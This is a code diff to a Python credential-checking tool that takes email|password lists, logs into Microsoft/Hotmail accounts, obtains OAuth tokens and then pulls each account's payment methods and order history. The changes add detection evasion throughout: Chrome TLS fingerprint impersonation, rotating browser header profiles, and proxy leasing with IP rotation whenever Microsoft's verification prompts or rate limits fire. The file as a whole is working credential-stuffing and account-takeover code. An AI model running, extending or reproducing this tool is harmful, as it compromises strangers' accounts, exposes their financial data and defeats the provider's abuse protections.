@@ -3,10 +3,16 @@ import os
 import queue
 import random
 import re
+import threading
 import time
 import urllib.parse
 
 import requests
+
+try:
+    from curl_cffi import requests as _cf_requests
+except ImportError:
+    _cf_requests = None
 
 from .browser import (
     get_payment_methods,
@@ -36,8 +42,41 @@ LOGIN_ACCOUNT_LOCKED = "AccountLocked"
 LOGIN_NOT_ACCESS_TOKEN = "NotAccessToken"
 LOGIN_ERROR = "Error"
 
-USER_AGENT = "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Thunderbird/128.2.3"
+USER_AGENT = (
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+    "(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+)
 TOKEN_URL = f"https://login.microsoftonline.com/{TENANT}/oauth2/v2.0/token"
+
+_BROWSER_PROFILES = (
+    {
+        "impersonate": "chrome131",
+        "user_agent": (
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+            "(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+        ),
+        "sec_ch_ua": '"Google Chrome";v="131", "Chromium";v="131", "Not_A Brand";v="24"',
+        "accept_language": "en-US,en;q=0.9",
+    },
+    {
+        "impersonate": "chrome124",
+        "user_agent": (
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+            "(KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
+        ),
+        "sec_ch_ua": '"Chromium";v="124", "Google Chrome";v="124", "Not-A.Brand";v="99"',
+        "accept_language": "en-US,en;q=0.9",
+    },
+    {
+        "impersonate": "chrome136",
+        "user_agent": (
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+            "(KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36"
+        ),
+        "sec_ch_ua": '"Chromium";v="136", "Google Chrome";v="136", "Not.A/Brand";v="99"',
+        "accept_language": "en-US,en;q=0.8",
+    },
+)
 
 
 def _safe_int(value, default_value: int) -> int:
@@ -76,13 +115,21 @@ def _pick_random_proxy(runtime_config, use_proxy: bool | None = None):
     if not runtime_config.proxy_file or not os.path.exists(runtime_config.proxy_file):
         return None
     try:
+        from vpn_proxy_client import probe_proxy_alive
+    except ImportError:
+        probe_proxy_alive = None
+    try:
         with open(runtime_config.proxy_file, "r", encoding="utf-8") as f:
             proxies = [line.strip() for line in f if line.strip()]
         if not proxies:
             return None
-        # Xoay vong round-robin cho moi lan check de 1 proxy khong bi dung qua nhieu
-        _WORKER_PROXY_INDEX += 1
-        return proxies[_WORKER_PROXY_INDEX % len(proxies)]
+        total = len(proxies)
+        for _ in range(total):
+            _WORKER_PROXY_INDEX += 1
+            cand = proxies[_WORKER_PROXY_INDEX % total]
+            if probe_proxy_alive is None or probe_proxy_alive(cand, timeout=4.5):
+                return cand
+        return None
     except Exception:
         return None
 
@@ -168,23 +215,85 @@ def _remove_account_from_source(accounts_file: str, account_line: str, file_lock
         return False
 
 
-def _create_ms_headers(extra: dict | None = None) -> dict[str, str]:
-    headers = {
-        "accept": "*/*",
-        "accept-encoding": "gzip, deflate",
-        "accept-language": "en-US,en;q=0.9",
-        "connection": "close",
-        "sec-ch-ua": '"Chromium";v="104", " Not A;Brand";v="99", "Google Chrome";v="104"',
-        "sec-ch-ua-mobile": "?0",
-        "sec-ch-ua-platform": "Windows",
-        "sec-fetch-dest": "empty",
-        "sec-fetch-mode": "cors",
-        "sec-fetch-site": "same-origin",
-        "user-agent": USER_AGENT,
-    }
+def _pick_browser_profile() -> dict[str, str]:
+    return random.choice(_BROWSER_PROFILES)
+
+
+def _create_ms_headers(
+    extra: dict | None = None,
+    *,
+    profile: dict[str, str] | None = None,
+    mode: str = "nav",
+    referer: str | None = None,
+    origin: str | None = None,
+) -> dict[str, str]:
+    prof = profile or _BROWSER_PROFILES[0]
+    if mode == "token":
+        headers = {
+            "accept": "application/json, text/plain, */*",
+            "accept-language": prof["accept_language"],
+            "content-type": "application/x-www-form-urlencoded",
+            "user-agent": prof["user_agent"],
+        }
+    elif mode == "form":
+        headers = {
+            "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+            "accept-language": prof["accept_language"],
+            "cache-control": "max-age=0",
+            "content-type": "application/x-www-form-urlencoded",
+            "sec-ch-ua": prof["sec_ch_ua"],
+            "sec-ch-ua-mobile": "?0",
+            "sec-ch-ua-platform": '"Windows"',
+            "sec-fetch-dest": "document",
+            "sec-fetch-mode": "navigate",
+            "sec-fetch-site": "same-origin",
+            "sec-fetch-user": "?1",
+            "upgrade-insecure-requests": "1",
+            "user-agent": prof["user_agent"],
+        }
+        if origin:
+            headers["origin"] = origin
+        if referer:
+            headers["referer"] = referer
+    else:
+        headers = {
+            "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+            "accept-language": prof["accept_language"],
+            "sec-ch-ua": prof["sec_ch_ua"],
+            "sec-ch-ua-mobile": "?0",
+            "sec-ch-ua-platform": '"Windows"',
+            "sec-fetch-dest": "document",
+            "sec-fetch-mode": "navigate",
+            "sec-fetch-site": "same-origin" if referer else "none",
+            "sec-fetch-user": "?1",
+            "upgrade-insecure-requests": "1",
+            "user-agent": prof["user_agent"],
+        }
+        if referer:
+            headers["referer"] = referer
     if extra:
         headers.update(extra)
     return headers
+
+
+def _create_login_session(proxy_config: dict[str, str] | None, profile: dict[str, str]):
+    """Tao session TLS giong trinh duyet Chrome (curl_cffi) de giam bi Microsoft chan 429/TooManyRequests."""
+    session = None
+    if _cf_requests is not None:
+        for imp in (profile.get("impersonate", "chrome"), "chrome"):
+            try:
+                session = _cf_requests.Session(impersonate=imp)
+                session.trust_env = False
+                break
+            except Exception:
+                session = None
+    if session is None:
+        session = requests.Session()
+        configure_requests_session(session)
+    if proxy_config:
+        session.proxies.update(proxy_config)
+    session._hotmail_ua = profile["user_agent"]
+    return session
 
 
 def _build_requests_proxy(proxy: str | None) -> tuple[dict[str, str] | None, str | None]:
@@ -216,6 +325,17 @@ def _is_retryable_network_error(message: str | None) -> bool:
         "self-signed certificate",
         "sslcertverificationerror",
         "sslerror",
+        "failed to perform",
+        "curl: (7)",
+        "curl: (28)",
+        "curl: (35)",
+        "curl: (52)",
+        "curl: (55)",
+        "curl: (56)",
+        "curl: (97)",
+        "proxy connect aborted",
+        "empty reply from server",
+        "recv failure",
     )
     return any(token in lower_text for token in tokens)
 
@@ -229,8 +349,51 @@ def _compute_proxy_attempt_timeout(timeout: int, proxy_enabled: bool, attempt_co
     return max(8, min(base_timeout, 15))
 
 
+_SHARED_PROXY_CLIENT = None
+_SHARED_PROXY_CLIENT_SIG = None
+_SHARED_PROXY_LOCK = threading.Lock()
+
+
+def _get_shared_proxy_client():
+    global _SHARED_PROXY_CLIENT, _SHARED_PROXY_CLIENT_SIG
+    worker_check_root = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+    data_dir = os.path.join(worker_check_root, "data")
+    config_dir = os.path.join(worker_check_root, "config")
+    try:
+        from vpn_proxy_client import DockerProxyClient, load_proxy_servers_from_disk
+    except ImportError:
+        return None
+    urls = load_proxy_servers_from_disk(data_dir=data_dir, config_dir=config_dir)
+    if not urls:
+        return None
+    sig = (tuple(urls),)
+    wid_file = os.path.join(data_dir, "worker_id.txt")
+    wid = ""
+    if os.path.exists(wid_file):
+        try:
+            with open(wid_file, "r", encoding="utf-8") as f:
+                wid = f.read().strip()
+        except Exception:
+            pass
+    if not wid:
+        wid = os.environ.get("RENDER_EXTERNAL_URL", "").strip() or os.environ.get("RENDER_SERVICE_NAME", "").strip() or "worker_check"
+    with _SHARED_PROXY_LOCK:
+        if _SHARED_PROXY_CLIENT is None or _SHARED_PROXY_CLIENT_SIG != (sig, wid):
+            _SHARED_PROXY_CLIENT = DockerProxyClient(urls, worker_id=wid)
+            _SHARED_PROXY_CLIENT_SIG = (sig, wid)
+        return _SHARED_PROXY_CLIENT
+
+
+def _mask_proxy_for_log(proxy_url: str | None) -> str:
+    text = str(proxy_url or "").strip()
+    if "@" in text:
+        scheme_part = text.split("://", 1)[0] + "://" if "://" in text else ""
+        return scheme_part + text.rsplit("@", 1)[-1]
+    return text
+
+
 def _rotate_local_proxy_ip(proxy_url: str | None) -> None:
-    """Yeu cau cong proxy local VPNToProxy doi sang IP US khac ngay lap tuc."""
+    """Yeu cau cong proxy local (neu dung) doi sang IP US khac ngay lap tuc."""
     text = str(proxy_url or "").strip()
     if not text:
         return
@@ -246,6 +409,42 @@ def _rotate_local_proxy_ip(proxy_url: str | None) -> None:
         pass
 
 
+def _rotate_login_proxy(
+    proxy_client,
+    lease_holder: list | None,
+    base_attempts: list[str | None],
+    idx: int,
+    total_attempts: int,
+    current_proxy: str | None,
+) -> bool:
+    """Tra proxy cu kem rotate=True va cap slot/IP moi cho lan thu ke tiep."""
+    if proxy_client is not None and lease_holder is not None:
+        proxy_client.release_direct_lease(lease_holder[0], rotate=True)
+        new_lease = proxy_client.lease_direct_proxy()
+        if new_lease is None:
+            time.sleep(0.8)
+            new_lease = proxy_client.lease_direct_proxy()
+        lease_holder[0] = new_lease
+        if new_lease and new_lease.get("proxy_url"):
+            base_attempts[idx % total_attempts] = new_lease["proxy_url"]
+            return True
+        return False
+
+    if total_attempts > 1:
+        next_proxy = base_attempts[(idx + 1) % total_attempts]
+        _rotate_local_proxy_ip(next_proxy)
+    else:
+        _rotate_local_proxy_ip(current_proxy)
+    return True
+
+
+def _too_many_retry_limit(message: str | None) -> int:
+    lower = str(message or "").lower()
+    if "too many incorrect" in lower or "bad user credential" in lower:
+        return 1
+    return 3
+
+
 def authenticate_with_retry(
     email: str,
     password: str,
@@ -255,9 +454,11 @@ def authenticate_with_retry(
     use_proxy: bool | None = None,
     preferred_proxy: str | None = None,
     max_attempts: int | None = None,
+    proxy_client=None,
+    lease_holder: list | None = None,
 ):
     proxy_enabled = runtime_config.use_proxy if use_proxy is None else bool(use_proxy)
-    attempts = _build_login_proxy_attempts(
+    attempts = [preferred_proxy] if (proxy_client is not None and preferred_proxy) else _build_login_proxy_attempts(
         runtime_config,
         use_proxy=proxy_enabled,
         preferred_proxy=preferred_proxy,
@@ -273,7 +474,6 @@ def authenticate_with_retry(
         LOGIN_SUCCESS,
         LOGIN_WRONG_PASS,
         LOGIN_NOT_EXIST,
-        LOGIN_TOO_MANY,
         LOGIN_ACCOUNT_LOCKED,
         LOGIN_NOT_ACCESS_TOKEN,
     }
@@ -282,34 +482,26 @@ def authenticate_with_retry(
     total_attempts = len(base_attempts)
     max_help_us_retries = 3
     help_us_retries = 0
+    too_many_retries = 0
     max_network_retries = max(total_attempts, 4)
     network_retries = 0
     idx = 0
 
-    while (
-        idx < total_attempts
-        or (proxy_enabled and last_status == LOGIN_HELP_US and help_us_retries < max_help_us_retries)
-        or (proxy_enabled and _is_retryable_network_error(last_message) and last_status not in non_retry_statuses and network_retries < max_network_retries)
-    ):
+    while True:
         proxy = base_attempts[idx] if idx < total_attempts else base_attempts[idx % total_attempts]
-        session = requests.Session()
-        configure_requests_session(session)
         proxy_config, proxy_error = _build_requests_proxy(proxy)
         if proxy_error:
             last_status = LOGIN_ERROR
             last_message = proxy_error
             last_tokens = None
             last_proxy = proxy
-            try:
-                session.close()
-            except Exception:
-                pass
             if proxy_enabled and proxy is not None and (idx + 1) < total_attempts:
                 idx += 1
                 continue
             break
-        if proxy_config:
-            session.proxies.update(proxy_config)
+
+        profile = _pick_browser_profile()
+        session = _create_login_session(proxy_config, profile)
         attempt_timeout = _compute_proxy_attempt_timeout(timeout, proxy_enabled, total_attempts)
 
         try:
@@ -319,6 +511,7 @@ def authenticate_with_retry(
                 password,
                 runtime_config,
                 attempt_timeout,
+                profile=profile,
             )
         except Exception as exc:
             status, message, tokens = LOGIN_ERROR, str(exc), None
@@ -337,26 +530,36 @@ def authenticate_with_retry(
         except Exception:
             pass
 
-        # Neu bi HelpUs va dang bat proxy -> doi sang IP khac va thu lai toi da 3 lan
+        # Neu bi HelpUs va dang bat proxy -> doi IP moi va thu lai toi da 3 lan
         if status == LOGIN_HELP_US and proxy_enabled and help_us_retries < max_help_us_retries:
             help_us_retries += 1
-            next_proxy = base_attempts[(idx + 1) % total_attempts]
-            _rotate_local_proxy_ip(next_proxy)
+            if not _rotate_login_proxy(proxy_client, lease_holder, base_attempts, idx, total_attempts, proxy):
+                break
+            idx += 1
+            continue
+
+        # Neu bi TooManyRequests va dang bat proxy -> doi IP moi + nghi nhip ngan tranh rate-limit roi thu lai
+        if status == LOGIN_TOO_MANY and proxy_enabled and too_many_retries < _too_many_retry_limit(last_message):
+            too_many_retries += 1
+            if not _rotate_login_proxy(proxy_client, lease_holder, base_attempts, idx, total_attempts, proxy):
+                break
+            time.sleep(random.uniform(0.9, 1.8))
             idx += 1
             continue
 
         should_retry = (
             proxy_enabled
             and status not in non_retry_statuses
-            and status != LOGIN_HELP_US
+            and status not in (LOGIN_HELP_US, LOGIN_TOO_MANY)
             and _is_retryable_network_error(message)
             and network_retries < max_network_retries
         )
         if not should_retry:
             break
         network_retries += 1
-        _rotate_local_proxy_ip(proxy)
-        time.sleep(0.8)
+        if not _rotate_login_proxy(proxy_client, lease_holder, base_attempts, idx, total_attempts, proxy):
+            break
+        time.sleep(0.5)
         idx += 1
 
     return final_session, last_status, last_message, last_tokens, last_proxy
@@ -617,7 +820,12 @@ def _categorize_login_response(response_text: str) -> tuple[str | None, str]:
     return None, ""
 
 
-def _resolve_followup_result(session: requests.Session, value: str | None, timeout: int) -> tuple[str | None, str | None]:
+def _resolve_followup_result(
+    session,
+    value: str | None,
+    timeout: int,
+    profile: dict[str, str] | None = None,
+) -> tuple[str | None, str | None]:
     current = str(value or "").strip()
     if not current:
         return None, None
@@ -628,7 +836,12 @@ def _resolve_followup_result(session: requests.Session, value: str | None, timeo
         code = _try_extract_authorization_code(current)
         if code:
             return current, current
-        response = session.get(current, headers=_create_ms_headers(), timeout=timeout, allow_redirects=False)
+        response = session.get(
+            current,
+            headers=_create_ms_headers(profile=profile, mode="nav", referer=current),
+            timeout=timeout,
+            allow_redirects=False,
+        )
         location = response.headers.get("Location")
         if location:
             current = urllib.parse.urljoin(current, location)
@@ -637,14 +850,22 @@ def _resolve_followup_result(session: requests.Session, value: str | None, timeo
     return current, current
 
 
-def _submit_hidden_form(session: requests.Session, post_url: str, resp_text: str, timeout: int) -> str | None:
+def _submit_hidden_form(
+    session,
+    post_url: str,
+    resp_text: str,
+    timeout: int,
+    profile: dict[str, str] | None = None,
+) -> str | None:
     fields = _extract_hidden_fields(resp_text)
     if not fields:
         return None
+    parsed = urllib.parse.urlparse(post_url)
+    origin = f"{parsed.scheme}://{parsed.netloc}" if parsed.scheme and parsed.netloc else None
     response = session.post(
         post_url,
         data=fields,
-        headers=_create_ms_headers({"content-type": "application/x-www-form-urlencoded"}),
+        headers=_create_ms_headers(profile=profile, mode="form", origin=origin, referer=post_url),
         timeout=timeout,
         allow_redirects=False,
     )
@@ -654,7 +875,13 @@ def _submit_hidden_form(session: requests.Session, post_url: str, resp_text: str
     return response.text
 
 
-def _handle_kmsi_page(session: requests.Session, page_url: str, resp_text: str, timeout: int) -> str | None:
+def _handle_kmsi_page(
+    session,
+    page_url: str,
+    resp_text: str,
+    timeout: int,
+    profile: dict[str, str] | None = None,
+) -> str | None:
     form_data = _extract_hidden_fields(resp_text)
     if not form_data:
         return None
@@ -666,7 +893,9 @@ def _handle_kmsi_page(session: requests.Session, page_url: str, resp_text: str, 
         action = urllib.parse.urljoin(page_url, action)
 
     form_data["ucaction"] = "No"
-    headers = _create_ms_headers({"content-type": "application/x-www-form-urlencoded"})
+    parsed = urllib.parse.urlparse(action)
+    origin = f"{parsed.scheme}://{parsed.netloc}" if parsed.scheme and parsed.netloc else None
+    headers = _create_ms_headers(profile=profile, mode="form", origin=origin, referer=page_url)
     kmsi_resp = session.post(action, data=form_data, headers=headers, timeout=timeout, allow_redirects=False)
     location = kmsi_resp.headers.get("Location")
     if location:
@@ -674,11 +903,19 @@ def _handle_kmsi_page(session: requests.Session, page_url: str, resp_text: str, 
     return kmsi_resp.text
 
 
-def _handle_consent_page(session: requests.Session, post_url: str, resp_text: str, timeout: int) -> str | None:
+def _handle_consent_page(
+    session,
+    post_url: str,
+    resp_text: str,
+    timeout: int,
+    profile: dict[str, str] | None = None,
+) -> str | None:
     form_data = _extract_hidden_fields(resp_text)
     if not form_data:
         return None
-    headers = _create_ms_headers({"content-type": "application/x-www-form-urlencoded"})
+    parsed = urllib.parse.urlparse(post_url)
+    origin = f"{parsed.scheme}://{parsed.netloc}" if parsed.scheme and parsed.netloc else None
+    headers = _create_ms_headers(profile=profile, mode="form", origin=origin, referer=post_url)
     session.post(post_url, data=form_data, headers=headers, timeout=timeout, allow_redirects=False)
     form_data["ucaction"] = "Yes"
     consent_resp = session.post(post_url, data=form_data, headers=headers, timeout=timeout, allow_redirects=False)
@@ -688,7 +925,15 @@ def _handle_consent_page(session: requests.Session, post_url: str, resp_text: st
     return consent_resp.text
 
 
-def request_login_and_token(session: requests.Session, email: str, password: str, runtime_config, timeout: int) -> tuple[str, str, dict | None]:
+def request_login_and_token(
+    session,
+    email: str,
+    password: str,
+    runtime_config,
+    timeout: int,
+    profile: dict[str, str] | None = None,
+) -> tuple[str, str, dict | None]:
+    prof = profile or _BROWSER_PROFILES[0]
     requested_scope = " ".join(SCOPES)
     auth_url = (
         f"https://login.microsoftonline.com/{TENANT}/oauth2/v2.0/authorize?"
@@ -704,10 +949,17 @@ def request_login_and_token(session: requests.Session, email: str, password: str
             }
         )
     )
-    post_headers = _create_ms_headers({"content-type": "application/x-www-form-urlencoded"})
+    token_headers = _create_ms_headers(profile=prof, mode="token")
 
     try:
-        response = session.get(auth_url, headers=_create_ms_headers(), timeout=timeout, allow_redirects=True)
+        response = session.get(
+            auth_url,
+            headers=_create_ms_headers(profile=prof, mode="nav"),
+            timeout=timeout,
+            allow_redirects=True,
+        )
+        if response.status_code == 429:
+            return LOGIN_TOO_MANY, "Too many sign-in attempts. Retry later.", None
         body = response.text
 
         match = re.search(r'https://login\.live\.com/ppsecure/post\.srf\?([^"\'\s<>]+)', body, re.IGNORECASE | re.DOTALL)
@@ -738,6 +990,12 @@ def request_login_and_token(session: requests.Session, email: str, password: str
             "CookieDisclosure": "0",
             "IsFidoSupported": "1",
         }
+        post_headers = _create_ms_headers(
+            profile=prof,
+            mode="form",
+            origin="https://login.live.com",
+            referer=str(getattr(response, "url", "") or post_url),
+        )
         login_resp = session.post(post_url, data=login_data, headers=post_headers, timeout=timeout, allow_redirects=False)
         redirect_or_body = login_resp.headers.get("Location") or login_resp.text
 
@@ -758,13 +1016,13 @@ def request_login_and_token(session: requests.Session, email: str, password: str
 
                 lower_url = followup_url.lower()
                 if "update?mkt=" in lower_url or "consent" in lower_url:
-                    redirect_or_body = _handle_consent_page(session, followup_url, login_resp.text, timeout)
+                    redirect_or_body = _handle_consent_page(session, followup_url, login_resp.text, timeout, prof)
                 elif "kmsi" in lower_url:
-                    redirect_or_body = _handle_kmsi_page(session, followup_url, login_resp.text, timeout)
+                    redirect_or_body = _handle_kmsi_page(session, followup_url, login_resp.text, timeout, prof)
                 elif "confirm?mkt=" in lower_url or "add?mkt=" in lower_url:
                     return LOGIN_HELP_US, "Additional verification required.", None
                 else:
-                    redirect_or_body = _submit_hidden_form(session, followup_url, login_resp.text, timeout)
+                    redirect_or_body = _submit_hidden_form(session, followup_url, login_resp.text, timeout, prof)
             else:
                 meta_or_js = _extract_meta_or_js_redirect(login_resp.text, post_url)
                 if meta_or_js:
@@ -781,13 +1039,13 @@ def request_login_and_token(session: requests.Session, email: str, password: str
                         return LOGIN_TOO_MANY, snippet, None
                     return LOGIN_ERROR, f"Unexpected post-login response (HTTP {login_resp.status_code}).", None
 
-        redirect_or_body, followup_url = _resolve_followup_result(session, redirect_or_body, timeout)
+        redirect_or_body, followup_url = _resolve_followup_result(session, redirect_or_body, timeout, prof)
         code = _try_extract_authorization_code(str(redirect_or_body or ""))
 
         if not code and redirect_or_body and not str(redirect_or_body).strip().startswith("http") and _looks_like_kmsi_page(str(redirect_or_body)):
-            kmsi_next = _handle_kmsi_page(session, followup_url or post_url, str(redirect_or_body), timeout)
+            kmsi_next = _handle_kmsi_page(session, followup_url or post_url, str(redirect_or_body), timeout, prof)
             if kmsi_next:
-                redirect_or_body, _ = _resolve_followup_result(session, kmsi_next, timeout)
+                redirect_or_body, _ = _resolve_followup_result(session, kmsi_next, timeout, prof)
                 code = _try_extract_authorization_code(str(redirect_or_body or ""))
 
         if not code:
@@ -805,7 +1063,7 @@ def request_login_and_token(session: requests.Session, email: str, password: str
                 "redirect_uri": REDIRECT_URI,
                 "scope": requested_scope,
             },
-            headers=post_headers,
+            headers=token_headers,
             timeout=timeout,
             allow_redirects=False,
         )
@@ -904,9 +1162,6 @@ def worker_main(
                 pass
 
             timeout_seconds, rest_seconds, use_proxy = _load_live_runtime_values(runtime_config)
-            proxy = _pick_random_proxy(runtime_config, use_proxy=use_proxy)
-            if use_proxy and proxy is None:
-                worker_log(log_queue, worker_id, "Khong tim thay proxy dang song, bo qua proxy cho worker nay.", level="WARN")
 
             clean_line = str(data or "").strip()
             # Ho tro linh hoat ca dinh dang email|password va email:password
@@ -942,7 +1197,35 @@ def worker_main(
                 _clear_current()
                 continue
 
-            worker_log(log_queue, worker_id, f"DATA = {data} | PROXY = {proxy}", level="INFO")
+            if not stop_event.is_set():
+                time.sleep(random.uniform(0.05, 0.25))
+
+            proxy_client = _get_shared_proxy_client() if use_proxy else None
+            lease_holder = [None]
+            if use_proxy and proxy_client is not None:
+                lease_holder[0] = proxy_client.lease_direct_proxy()
+                if lease_holder[0] is not None:
+                    proxy = lease_holder[0]["proxy_url"]
+                else:
+                    # Neu cum docker_proxy chua co proxy song -> doi nhip ngan va thu xin lai 1 vong nua
+                    time.sleep(1.5)
+                    lease_holder[0] = proxy_client.lease_direct_proxy()
+                    proxy = lease_holder[0]["proxy_url"] if lease_holder[0] else _pick_random_proxy(runtime_config, use_proxy=True)
+            else:
+                proxy = _pick_random_proxy(runtime_config, use_proxy=use_proxy)
+
+            if use_proxy and proxy is None:
+                worker_log(log_queue, worker_id, "Khong co proxy nao con song sau khi kiem tra, tam hoan tai khoan nay tranh Error.", level="WARN")
+                save_data(
+                    _format_output_entry(data, "NoLiveProxy", "Khong co proxy con song"),
+                    file_lock,
+                    runtime_config.output.stop_file,
+                    log_queue,
+                )
+                _clear_current()
+                continue
+
+            worker_log(log_queue, worker_id, f"DATA = {data} | PROXY = {_mask_proxy_for_log(proxy)}", level="INFO")
 
             try:
                 session, login_status, login_message, tokens, used_proxy = authenticate_with_retry(
@@ -953,9 +1236,11 @@ def worker_main(
                     use_proxy=use_proxy,
                     preferred_proxy=proxy,
                     max_attempts=None,
+                    proxy_client=proxy_client,
+                    lease_holder=lease_holder,
                 )
                 if used_proxy and used_proxy != proxy:
-                    worker_log(log_queue, worker_id, f"Retry login voi proxy khac: {used_proxy}", level="INFO")
+                    worker_log(log_queue, worker_id, f"Retry login voi proxy khac: {_mask_proxy_for_log(used_proxy)}", level="INFO")
                 try:
                     if login_status == LOGIN_NOT_EXIST:
                         worker_log(log_queue, worker_id, "Tai khoan khong ton tai.", level="WARN")
@@ -1053,9 +1338,10 @@ def worker_main(
                         continue
 
                     try:
+                        session_ua = getattr(session, "_hotmail_ua", USER_AGENT)
                         payment_info, payment_err = get_payment_methods(
                             session,
-                            USER_AGENT,
+                            session_ua,
                             timeout_seconds,
                         )
                         if payment_info:
@@ -1072,7 +1358,7 @@ def worker_main(
 
                         orders_text, order_market, orders_err = get_order_history(
                             session,
-                            USER_AGENT,
+                            session_ua,
                             timeout_seconds,
                         )
                         if orders_err:
@@ -1124,6 +1410,11 @@ def worker_main(
                             session.close()
                     except Exception:
                         pass
+                    if proxy_client is not None and lease_holder[0] is not None:
+                        proxy_client.release_direct_lease(lease_holder[0], rotate=True)
+                        lease_holder[0] = None
+                    elif use_proxy and not stop_event.is_set() and (used_proxy or proxy):
+                        _rotate_local_proxy_ip(used_proxy or proxy)
 
                 _clear_current()
 
